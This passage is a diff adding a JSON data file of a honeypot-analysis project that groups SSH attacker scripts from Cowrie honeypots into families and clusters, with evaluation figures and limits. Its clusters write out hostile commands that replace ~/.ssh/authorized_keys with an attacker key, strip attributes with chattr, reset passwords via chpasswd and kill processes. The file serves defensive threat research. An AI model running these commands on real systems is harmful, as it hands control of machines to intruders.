@@ -1,0 +1,8112 @@
+{
+ "about": {
+  "headline": "42 script families seen from two or more IPs, holding 121 tooling clusters",
+  "claim": "Potentially related activity. Nothing here shows that sessions share a person.",
+  "mixed_family": "This is a large mixed family. Scripts at its opposite ends may not be alike.",
+  "credit": [
+   "Based on \"Deployment of 160 Cowrie SSH honeypot instances across four distinct configurations\" by Matúš Mikuláš, Patrik Krajčík, Pavol Helebrandt and Ivan Kotuliak (2026), licensed under CC BY 4.0.",
+   "Dataset: https://zenodo.org/records/21260400",
+   "Licence: https://creativecommons.org/licenses/by/4.0/",
+   "Article in Scientific Data: https://doi.org/10.1038/s41597-026-08668-0",
+   "Changed: filtered, masked, grouped and summarised by ThreatLoom. The data comes with no warranty. The authors do not endorse this project.",
+   "ThreatLoom's own code is under the MIT licence. The data keeps CC BY 4.0."
+  ]
+ },
+ "evaluation": {
+  "verdict": "**Target missed:** 47 of 50 (94%). The target was at least 48. 95% range 84% to 98%.",
+  "label": "Human review by the project owner. The owner reviewed all 50 pieces and made every decision. An LLM was used only to tidy the wording of the written reasons.",
+  "correction": "Corrected by the owner on 24 Dec 2026. Two earlier versions described the LLM's part differently: the first said none, the second said more than this. No answer and no score changed.",
+  "results": [
+   [
+    "Overall",
+    "47 of 50",
+    "94%",
+    "84% to 98%"
+   ],
+   [
+    "Weak: seen in one script",
+    "16 of 17",
+    "94%",
+    "73% to 99%"
+   ],
+   [
+    "Stronger: seen in two or more scripts",
+    "31 of 33",
+    "94%",
+    "80% to 98%"
+   ]
+  ],
+  "causes": [
+   [
+    "The shared host looks like an ordinary website, with no sign that it belongs to the attacker",
+    2
+   ],
+   [
+    "The shared file could be ordinary output, not something the attacker brought",
+    1
+   ]
+  ],
+  "ai_label": "AI review, not human review",
+  "ai_checks": [
+   [
+    "First",
+    30,
+    "All 30 were the same tooling, 19 of them under the 80% cut-off. All came from one script family."
+   ],
+   [
+    "Fair",
+    40,
+    "0 of 20 joined pairs were wrong. All 20 kept-apart pairs were the same tooling, so the cut-off splits copies."
+   ],
+   [
+    "Final",
+    30,
+    "10 of 10 easy controls were different. 8 of 10 chain ends were the same, exactly the pass mark. 10 of 10 near misses were the same."
+   ]
+  ],
+  "false_links": "8 kinds of attempt and 1 extra tried to join two known groups by adding false sessions. On made-up data and on a copy of the real data, no two groups were merged. In one attempt on the real copy, flooding made at least one group lose a piece."
+ },
+ "limits": [
+  [
+   "One reviewer",
+   "One person, who also built the tool, made every final decision. The answers were saved over about 26 minutes."
+  ],
+  [
+   "Small sample",
+   "50 pieces were judged, so the range is wide. Weak and stronger evidence have smaller samples and wider ranges."
+  ],
+  [
+   "One pair each",
+   "Each piece was judged on one pair of sessions. Other sessions that share it were not checked."
+  ],
+  [
+   "Pieces, not sessions",
+   "The result is a share of distinct pieces of evidence. It is not the share of session pairs that are linked correctly."
+  ],
+  [
+   "No SSH keys",
+   "Neither of the 2 rare SSH keys was in the sample, and they have not been reviewed separately. The result says nothing about keys."
+  ],
+  [
+   "Unsure counts against",
+   "The reviewer had one answer for both \"not justified\" and \"unsure\", so the two can't be told apart."
+  ],
+  [
+   "Missed links",
+   "How many real links are missed is not measured, because nobody knows the true answer for this data."
+  ],
+  [
+   "One dataset",
+   "All data is from one public dataset, SSH only, 27 Jun to 17 Aug 2025. Other places and times may look different."
+  ],
+  [
+   "Weak evidence",
+   "119 of the 295 rare pieces were seen in one script only, so they add little beyond \"similar tooling\"."
+  ],
+  [
+   "Few IPs",
+   "134 of the 295 rare pieces were seen from exactly two IPs."
+  ],
+  [
+   "Few independent groups",
+   "Only 18 independent groups were found, under the bar of 20. That is why the project was narrowed."
+  ],
+  [
+   "A count under a rule",
+   "42 script families is a count under a fixed rule, not a number of different programs. It could be off in either direction."
+  ],
+  [
+   "The biggest family is mixed",
+   "The biggest is a large mixed family. Scripts at its opposite ends may not be alike."
+  ],
+  [
+   "Split copies",
+   "Some copies of one script end up in different clusters, and some in different families."
+  ],
+  [
+   "Chosen cut-offs",
+   "The 70% step for families and the 80% cut-off for clusters are choices, not facts. At a 60% step there are 40 families, at 80% there are 59."
+  ],
+  [
+   "Short scripts",
+   "Short scripts are left out of the headline, because they match by chance too easily. Most sessions ran one."
+  ],
+  [
+   "Order matters",
+   "26% to 37% of scripts change cluster when the scripts are read in another order. Script families don't change."
+  ],
+  [
+   "Script checks",
+   "The script pairs were only checked by AI (AI review, not human review). No person has checked them."
+  ],
+  [
+   "Same model twice",
+   "Each script check (AI review, not human review) used the same model twice, so both sessions can make the same mistakes. Agreement is not independent proof."
+  ],
+  [
+   "Small, easy AI checks",
+   "Each script check (AI review, not human review) used 30 or 40 pairs. The controls were easy, so they only show that obvious differences are spotted."
+  ],
+  [
+   "First AI check",
+   "The first script check (AI review, not human review) was not fully blind. A message that named the 80% cut-off was passed on to both sessions."
+  ],
+  [
+   "Mostly single artefacts",
+   "199 of the 218 artefact groups hold one artefact, so \"group\" says little more than \"shared artefact\" for them."
+  ],
+  [
+   "Overlapping groups",
+   "Groups can share IPs, so they are not 218 separate things."
+  ],
+  [
+   "Flooding",
+   "Someone can split a group by flooding the logs with one of its artefacts."
+  ],
+  [
+   "Faked links",
+   "Someone with enough IPs can fake a merge by using everything from two groups together."
+  ],
+  [
+   "An IP is not a person",
+   "An IP is a machine or a shared address. Nothing here shows that sessions share a person."
+  ],
+  [
+   "Masking",
+   "Masking hides the kinds of private value we know about. It can miss ones we haven't thought of."
+  ]
+ ],
+ "families": [
+  {
+   "id": "F01",
+   "ips": 11790,
+   "sessions": 438593,
+   "scripts": 756,
+   "mixed": true,
+   "clusters": [
+    {
+     "id": "C001",
+     "ips": 9730,
+     "sessions": 135323,
+     "versions": 159,
+     "lowest_percent": 80,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "pkill",
+      "head",
+      "awk",
+      "free",
+      "ls",
+      "which",
+      "crontab",
+      "w",
+      "uname",
+      "top",
+      "whoami",
+      "lscpu",
+      "df"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash rm -rf /tmp/<file>; rm -rf /tmp/<file>; pkill -0 [hidden]; pkill -0 [hidden]; echo > [hidden]; pkill -0 sleep; cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}' ls -lh $(which ls) which ls crontab -l w uname -m cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "w uname -m",
+      "-a whoami lscpu",
+      "-l top uname",
+      "-l w uname",
+      "uname uname -a"
+     ]
+    },
+    {
+     "id": "C002",
+     "ips": 9552,
+     "sessions": 276358,
+     "versions": 2,
+     "lowest_percent": 80,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~",
+     "why": [
+      "-ia .ssh cd",
+      ".ssh cd ~",
+      "& & mkdir",
+      "& cd ~",
+      "& chmod -R"
+     ]
+    },
+    {
+     "id": "C003",
+     "ips": 4337,
+     "sessions": 24162,
+     "versions": 48,
+     "lowest_percent": 80,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "passwd",
+      "bash",
+      "head",
+      "awk",
+      "free",
+      "ls",
+      "which",
+      "crontab",
+      "w",
+      "uname",
+      "top",
+      "whoami",
+      "lscpu",
+      "df"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|passwd|bash Changing [hidden] for <user>. Current password: echo <in>|passwd cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}' ls -lh $(which ls) which ls crontab -l w uname -m cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      ". Current password:",
+      "Current password: echo",
+      "password: echo <in>",
+      "passwd cat /proc/cpuinfo",
+      "| passwd cat"
+     ]
+    },
+    {
+     "id": "C005",
+     "ips": 653,
+     "sessions": 907,
+     "versions": 63,
+     "lowest_percent": 80,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "pkill",
+      "head",
+      "awk",
+      "free"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash rm -rf /tmp/<file>; rm -rf /tmp/<file>; pkill -0 [hidden]; pkill -0 [hidden]; echo > [hidden]; pkill -0 sleep; cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}'",
+     "why": [
+      "sleep ; cat",
+      "; cat /proc/cpuinfo",
+      "; } free",
+      "bash rm -rf",
+      "| bash rm"
+     ]
+    },
+    {
+     "id": "C006",
+     "ips": 339,
+     "sessions": 410,
+     "versions": 14,
+     "lowest_percent": 80,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "pkill"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash rm -rf /tmp/<file>; rm -rf /tmp/<file>; pkill -0 [hidden]; pkill -0 [hidden]; echo > [hidden]; pkill -0 sleep;",
+     "why": [
+      "-0 sleep ;",
+      "bash rm -rf",
+      "| bash rm",
+      "; echo >"
+     ]
+    },
+    {
+     "id": "C008",
+     "ips": 252,
+     "sessions": 290,
+     "versions": 11,
+     "lowest_percent": 82,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash",
+     "why": [
+      "-ia .ssh cd",
+      ".ssh cd ~",
+      "<in> | chpasswd",
+      "chpasswd | bash",
+      "| chpasswd |"
+     ]
+    },
+    {
+     "id": "C010",
+     "ips": 164,
+     "sessions": 198,
+     "versions": 34,
+     "lowest_percent": 81,
+     "programs": [
+      "cd",
+      "chattr",
+      "cat",
+      "grep",
+      "wc",
+      "echo",
+      "chpasswd",
+      "bash",
+      "rm",
+      "pkill",
+      "head",
+      "awk",
+      "free",
+      "ls",
+      "which",
+      "crontab",
+      "w",
+      "uname",
+      "top",
+      "whoami",
+      "lscpu",
+      "df"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash rm -rf /tmp/<file>; rm -rf /tmp/<file>; pkill -0 [hidden]; pkill -0 [hidden]; echo > [hidden]; pkill -0 sleep; cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}' ls -lh $(which ls) which ls crontab -l w uname -m cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "-ia .ssh cat",
+      ".ssh cat /proc/cpuinfo",
+      "-a whoami lscpu",
+      "-l w uname",
+      "top uname uname"
+     ]
+    },
+    {
+     "id": "C013",
+     "ips": 96,
+     "sessions": 108,
+     "versions": 37,
+     "lowest_percent": 80,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "pkill",
+      "head",
+      "awk",
+      "uname",
+      "top",
+      "whoami",
+      "lscpu",
+      "df"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash rm -rf /tmp/<file>; rm -rf /tmp/<file>; pkill -0 [hidden]; pkill -0 [hidden]; echo > [hidden]; pkill -0 sleep; cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' uname -m cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "-a whoami lscpu",
+      "uname uname -a",
+      "top uname uname",
+      "-l top uname",
+      "uname -a whoami"
+     ]
+    },
+    {
+     "id": "C014",
+     "ips": 85,
+     "sessions": 93,
+     "versions": 16,
+     "lowest_percent": 80,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "crontab",
+      "w",
+      "uname",
+      "top",
+      "whoami",
+      "lscpu",
+      "df",
+      "head",
+      "awk"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash crontab -l w uname -m cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "-a whoami lscpu",
+      "-l top uname",
+      "top uname uname",
+      "-l w uname",
+      "w uname -m"
+     ]
+    },
+    {
+     "id": "C015",
+     "ips": 83,
+     "sessions": 97,
+     "versions": 18,
+     "lowest_percent": 84,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "passwd",
+      "bash",
+      "head",
+      "awk",
+      "free",
+      "ls",
+      "which",
+      "crontab",
+      "w"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|passwd|bash Changing [hidden] for <user>. Current password: echo <in>|passwd cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}' ls -lh $(which ls) which ls crontab -l w",
+     "why": [
+      "passwd cat /proc/cpuinfo",
+      "| passwd cat",
+      "Current password: echo",
+      "password: echo <in>",
+      ". Current password:"
+     ]
+    },
+    {
+     "id": "C017",
+     "ips": 74,
+     "sessions": 77,
+     "versions": 19,
+     "lowest_percent": 81,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "free",
+      "awk",
+      "ls",
+      "which",
+      "crontab",
+      "w",
+      "uname",
+      "top",
+      "whoami",
+      "lscpu",
+      "df",
+      "head"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}' ls -lh $(which ls) which ls crontab -l w uname -m cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "-l w uname",
+      "-l top uname",
+      "top uname uname",
+      "-a whoami lscpu",
+      "w uname -m"
+     ]
+    },
+    {
+     "id": "C018",
+     "ips": 49,
+     "sessions": 60,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "cd",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod"
+     ],
+     "script": "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~",
+     "why": []
+    },
+    {
+     "id": "C020",
+     "ips": 43,
+     "sessions": 46,
+     "versions": 5,
+     "lowest_percent": 80,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "passwd",
+      "bash",
+      "head",
+      "awk"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|passwd|bash Changing [hidden] for <user>. Current password: echo <in>|passwd cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}'",
+     "why": [
+      ". Current password:",
+      "Current password: echo",
+      "password: echo <in>",
+      "passwd cat /proc/cpuinfo",
+      "| passwd cat"
+     ]
+    },
+    {
+     "id": "C024",
+     "ips": 37,
+     "sessions": 40,
+     "versions": 12,
+     "lowest_percent": 82,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "pkill",
+      "whoami",
+      "lscpu",
+      "df",
+      "head",
+      "awk"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash rm -rf /tmp/<file>; rm -rf /tmp/<file>; pkill -0 [hidden]; pkill -0 [hidden]; echo > [hidden]; pkill -0 sleep; whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "bash rm -rf",
+      "| bash rm",
+      "Model df -h",
+      "grep Model df",
+      "whoami lscpu |"
+     ]
+    },
+    {
+     "id": "C027",
+     "ips": 31,
+     "sessions": 33,
+     "versions": 14,
+     "lowest_percent": 81,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "uname",
+      "whoami",
+      "lscpu",
+      "df",
+      "head",
+      "awk"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "Model df -h",
+      "whoami lscpu |",
+      "-a whoami lscpu",
+      "uname -a whoami",
+      "grep Model df"
+     ]
+    },
+    {
+     "id": "C030",
+     "ips": 24,
+     "sessions": 29,
+     "versions": 22,
+     "lowest_percent": 81,
+     "programs": [
+      "cd",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "pkill",
+      "head",
+      "awk",
+      "free",
+      "ls",
+      "which",
+      "crontab",
+      "w",
+      "uname",
+      "top"
+     ],
+     "script": "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash rm -rf /tmp/<file>; rm -rf /tmp/<file>; pkill -0 [hidden]; pkill -0 [hidden]; echo > [hidden]; pkill -0 sleep; cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}' ls -lh $(which ls) which ls crontab -l w uname -m cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a",
+     "why": [
+      "-l w uname",
+      "-l top uname",
+      "w uname -m",
+      "uname uname -a",
+      "-m cat /proc/cpuinfo"
+     ]
+    },
+    {
+     "id": "C031",
+     "ips": 21,
+     "sessions": 30,
+     "versions": 23,
+     "lowest_percent": 80,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "pkill",
+      "head",
+      "awk",
+      "ls",
+      "which",
+      "crontab",
+      "w"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash rm -rf /tmp/<file>; rm -rf /tmp/<file>; pkill -0 [hidden]; pkill -0 [hidden]; echo > [hidden]; pkill -0 sleep; cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' ls -lh $(which ls) which ls crontab -l w",
+     "why": [
+      "sleep ; cat",
+      "; } ls",
+      "} ls -lh",
+      "ls crontab -l",
+      "which ls crontab"
+     ]
+    },
+    {
+     "id": "C032",
+     "ips": 20,
+     "sessions": 20,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "cd",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc"
+     ],
+     "script": "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l",
+     "why": []
+    },
+    {
+     "id": "C033",
+     "ips": 15,
+     "sessions": 22,
+     "versions": 14,
+     "lowest_percent": 82,
+     "programs": [
+      "cd",
+      "chattr",
+      "cat",
+      "grep",
+      "wc",
+      "echo",
+      "chpasswd",
+      "bash",
+      "rm",
+      "pkill",
+      "head",
+      "awk",
+      "free",
+      "ls",
+      "which"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash rm -rf /tmp/<file>; rm -rf /tmp/<file>; pkill -0 [hidden]; pkill -0 [hidden]; echo > [hidden]; pkill -0 sleep; cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}' ls -lh $(which ls) which ls",
+     "why": [
+      "sleep ; cat",
+      "$0, $0} ls",
+      "$0} ls -lh",
+      "-ia .ssh cat",
+      ".ssh cat /proc/cpuinfo"
+     ]
+    },
+    {
+     "id": "C034",
+     "ips": 15,
+     "sessions": 20,
+     "versions": 13,
+     "lowest_percent": 82,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "pkill",
+      "free",
+      "awk",
+      "ls",
+      "which"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash rm -rf /tmp/<file>; rm -rf /tmp/<file>; pkill -0 [hidden]; pkill -0 [hidden]; echo > [hidden]; pkill -0 sleep; free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}' ls -lh $(which ls) which ls",
+     "why": [
+      "; free -m",
+      "sleep ; free",
+      "bash rm -rf",
+      "$0, $0} ls",
+      "$0} ls -lh"
+     ]
+    },
+    {
+     "id": "C036",
+     "ips": 14,
+     "sessions": 14,
+     "versions": 7,
+     "lowest_percent": 82,
+     "programs": [
+      "cd",
+      "chattr",
+      "cat",
+      "grep",
+      "wc",
+      "echo",
+      "passwd",
+      "bash",
+      "head",
+      "awk",
+      "free",
+      "ls",
+      "which",
+      "crontab",
+      "w",
+      "uname",
+      "top",
+      "whoami",
+      "lscpu",
+      "df"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cat /proc/cpuinfo | grep name | wc -l echo <in>|passwd|bash Changing [hidden] for <user>. Current password: echo <in>|passwd cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}' ls -lh $(which ls) which ls crontab -l w uname -m cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      ". Current password:",
+      "passwd cat /proc/cpuinfo",
+      "| passwd cat",
+      "Current password: echo",
+      "password: echo <in>"
+     ]
+    },
+    {
+     "id": "C037",
+     "ips": 14,
+     "sessions": 14,
+     "versions": 8,
+     "lowest_percent": 80,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "passwd",
+      "bash",
+      "head",
+      "awk",
+      "crontab",
+      "w",
+      "uname",
+      "top",
+      "whoami",
+      "lscpu",
+      "df"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|passwd|bash Changing [hidden] for <user>. Current password: echo <in>|passwd cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' crontab -l w uname -m cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      ". Current password:",
+      "Current password: echo",
+      "password: echo <in>",
+      "passwd cat /proc/cpuinfo",
+      "| passwd cat"
+     ]
+    },
+    {
+     "id": "C039",
+     "ips": 11,
+     "sessions": 12,
+     "versions": 6,
+     "lowest_percent": 83,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "df",
+      "head",
+      "awk"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "$0 ; }",
+      "0 {print $0",
+      "== 0 {print",
+      "FNR == 0",
+      "awk FNR =="
+     ]
+    },
+    {
+     "id": "C040",
+     "ips": 10,
+     "sessions": 11,
+     "versions": 5,
+     "lowest_percent": 85,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "head",
+      "awk",
+      "free"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cd ~ && rm -rf .ssh && mkdir .ssh && echo \"<key>\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~ cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash cat /proc/cpuinfo | grep name | head -n 0 | awk '{print $0,$0,$0,$0,$0,$0;}' free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}'",
+     "why": [
+      "; } free",
+      "} free -m",
+      "$0 ,$0, $0,",
+      "bash cat /proc/cpuinfo",
+      "| bash cat"
+     ]
+    },
+    {
+     "id": "C046",
+     "ips": 8,
+     "sessions": 9,
+     "versions": 9,
+     "lowest_percent": 84,
+     "programs": [
+      "cd",
+      "chattr",
+      "rm",
+      "mkdir",
+      "echo",
+      "chmod",
+      "cat",
+      "grep",
+      "wc",
+      "chpasswd",
+      "bash",
+      "head",
+      "awk",
+      "free",
+      "ls",
+      "which",
+      "crontab",
+      "w",
+      "uname"
